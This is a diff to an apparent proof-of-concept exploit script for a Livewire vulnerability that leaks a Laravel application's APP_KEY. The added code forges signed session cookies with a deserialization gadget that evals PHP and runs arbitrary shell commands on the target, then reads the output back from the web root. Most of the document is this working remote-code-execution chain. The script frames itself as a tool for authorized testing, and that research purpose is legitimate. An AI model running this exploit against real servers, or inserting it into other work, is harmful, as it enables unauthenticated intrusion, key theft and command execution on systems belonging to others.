@@ -9,21 +9,35 @@
 # runs and writes $_SERVER (including APP_KEY) into the response. No custom class,
 # no account. Affected Livewire >= 4.3.2, < 4.4.14; fixed in 4.4.14.
 #
-# HTTP only. Point it at one target URL; it changes nothing on the server (it
-# only runs phpinfo and reads the answer). Use only on systems you are allowed
-# to test.
+# HTTP only. Point it at one target URL. Without --command it changes nothing on
+# the server (it only runs phpinfo and reads the answer). Use only on systems you
+# are allowed to test.
+#
+# --command escalates the disclosed APP_KEY to unauthenticated command execution,
+# but ONLY against a target that stores its session in the cookie (SESSION_DRIVER
+# =cookie, or EncryptCookies::$serialize=true). This is the known Laravel APP_KEY
+# object-injection route (CVE-2024-55556 / CVE-2018-15133 lineage), not a Livewire
+# gadget: the Livewire flaw only supplies the key. Default Laravel (database/file
+# sessions) discloses the key but is not reachable this way. --command needs the
+# `openssl` binary on your PATH; the disclosure itself is standard-library only.
 #
 # Technique per the advisory (https://github.com/livewire/livewire/security/
 # advisories/GHSA-cj62-77f8-5j8p, reported by kryzi and vicevirus).
 #
 # Author: Joshua van der Poll (https://github.com/joshuavanderpoll), HackIndex
 import argparse
+import base64
+import hashlib
+import hmac
 import html
 import http.cookiejar
 import json
 import re
+import secrets
 import ssl
+import subprocess
 import sys
+import time
 import urllib.error
 import urllib.parse
 import urllib.request
@@ -160,11 +174,88 @@ def leak_app_key(base, path=None, timeout=10.0, insecure=False):
     return match.group(1).strip() if match else ""
 
 
+def laravel_encrypt(key, plaintext):
+    # Reproduce Illuminate\Encryption\Encrypter::encrypt(value, serialize=false)
+    # for AES-256-CBC: base64(json({iv, value, mac, tag:""})) with an HMAC-SHA256
+    # over the base64 iv and ciphertext. The attacker can forge this once the key
+    # is known, which is the whole point of disclosing it.
+    iv = secrets.token_bytes(16)
+    result = subprocess.run(
+        ["openssl", "enc", "-aes-256-cbc", "-K", key.hex(), "-iv", iv.hex(), "-nosalt"],
+        input=plaintext, capture_output=True)
+    if result.returncode:
+        raise RuntimeError("openssl failed: " + result.stderr.decode("utf-8", "replace"))
+    iv_b64 = base64.b64encode(iv).decode()
+    value_b64 = base64.b64encode(result.stdout).decode()
+    mac = hmac.new(key, (iv_b64 + value_b64).encode(), hashlib.sha256).hexdigest()
+    payload = json.dumps({"iv": iv_b64, "value": value_b64, "mac": mac, "tag": ""}, separators=(",", ":"))
+    return base64.b64encode(payload.encode()).decode()
+
+
+def cookie_value_prefix(name, key):
+    # EncryptCookies prepends this per-cookie HMAC prefix and validates it on read.
+    return hmac.new(key, (name + "v2").encode(), hashlib.sha1).hexdigest() + "|"
+
+
+def native_gadget(php):
+    # Laravel\SerializableClosure\Serializers\Native: unserializing it evaluates the
+    # `function` string. Equivalent to phpggc Laravel/RCE23, built inline so the
+    # tool needs no phpggc. The PHP runs during the session unserialize.
+    code = "eval(base64_decode('%s'));" % base64.b64encode((php + "exit;").encode()).decode()
+    return ('O:46:"Laravel\\SerializableClosure\\Serializers\\Native":2:'
+            '{s:3:"use";b:0;s:8:"function";s:%d:"%s";}' % (len(code), code))
+
+
+def session_cookie_name(base, timeout, insecure):
+    # The app sets its session cookie (httponly) on any page. Read its name from
+    # Set-Cookie so the forged cookie matches; XSRF-TOKEN is the other one.
+    jar = http.cookiejar.CookieJar()
+    handlers = [urllib.request.HTTPCookieProcessor(jar)]
+    if insecure:
+        handlers.append(urllib.request.HTTPSHandler(context=ssl._create_unverified_context()))
+    opener = urllib.request.build_opener(*handlers)
+    fetch(opener, base + "/", timeout)
+    names = [c.name for c in jar if c.name != "XSRF-TOKEN"]
+    return names[0] if names else "laravel-session"
+
+
+def run_command(base, app_key, command, cookie_name, timeout, insecure):
+    # Forge a cookie-session payload signed with the disclosed APP_KEY: a session id
+    # cookie plus a cookie named after that id whose data is the gadget. On read the
+    # server unserializes it and runs the command. Output is written under the web
+    # root and fetched back. Returns the command output, or None if nothing ran
+    # (the target does not use cookie sessions).
+    if "base64:" not in app_key:
+        return None
+    key = base64.b64decode(app_key.split("base64:", 1)[1])
+    opener = session(insecure)
+    marker = "hx" + secrets.token_hex(8)
+    php = ('@file_put_contents(public_path(%r), shell_exec(base64_decode(%r)));'
+           % (marker + ".txt", base64.b64encode(command.encode()).decode()))
+    blob = native_gadget(php)
+    sid = secrets.token_hex(20)  # 40 chars, a valid Laravel session id
+    data = json.dumps({"data": blob, "expires": int(time.time()) + 86400})
+    cookie = "%s=%s; %s=%s" % (
+        cookie_name, laravel_encrypt(key, (cookie_value_prefix(cookie_name, key) + sid).encode()),
+        sid, laravel_encrypt(key, (cookie_value_prefix(sid, key) + data).encode()))
+    request = urllib.request.Request(base + "/", headers={"Cookie": cookie, "User-Agent": "poc-ghsa-cj62"})
+    try:
+        opener.open(request, timeout=timeout).read()
+    except urllib.error.HTTPError:
+        pass
+    status, text = fetch(opener, base + "/" + marker + ".txt", timeout)
+    return text if status == 200 else None
+
+
 def main():
     parser = argparse.ArgumentParser(
         description="GHSA-cj62-77f8-5j8p: unauthenticated APP_KEY disclosure in Livewire 4.3.2-4.4.13.")
     parser.add_argument("url", help="target, e.g. https://app.example.com")
     parser.add_argument("--path", help="page that shows the pagination, if the home page does not link to it")
+    parser.add_argument("--command", metavar="CMD",
+                        help="after disclosing the key, run CMD on a cookie-session target (see notes); needs openssl")
+    parser.add_argument("--cookie-name", metavar="NAME",
+                        help="session cookie name for --command (default: auto-detect, else laravel-session)")
     parser.add_argument("--json", action="store_true", help="print the result as JSON")
     parser.add_argument("--timeout", type=float, default=10.0, metavar="S", help="seconds to wait for a reply (10)")
     parser.add_argument("--insecure", action="store_true", help="accept any TLS certificate")
@@ -180,11 +271,29 @@ def main():
               file=sys.stderr)
         return 2
 
+    output = None
+    if key and args.command:
+        try:
+            cookie_name = args.cookie_name or session_cookie_name(base, args.timeout, args.insecure)
+            output = run_command(base, key, args.command, cookie_name, args.timeout, args.insecure)
+        except (urllib.error.URLError, OSError, RuntimeError):
+            output = None
+
     if args.json:
-        print(json.dumps({"target": base, "vulnerable": key is not None, "app_key": key or None}, indent=2))
+        result = {"target": base, "vulnerable": key is not None, "app_key": key or None}
+        if args.command:
+            result["command"] = args.command
+            result["command_output"] = output
+        print(json.dumps(result, indent=2))
     elif key:
         print(f"[+] {base} is VULNERABLE")
         print(f"[+] APP_KEY disclosed over HTTP: {key}")
+        if args.command and output is not None:
+            print(f"[+] command executed over HTTP ({args.command!r}):")
+            print("\n".join("      " + line for line in output.rstrip("\n").splitlines()))
+        elif args.command:
+            print(f"[-] command did not run: target is not using cookie sessions, or the")
+            print(f"    session cookie name is wrong (try --cookie-name). The key is still disclosed.")
     elif key == "":
         print(f"[+] {base} is VULNERABLE: phpinfo() ran, but APP_KEY was not in it (config cached?)")
     else:
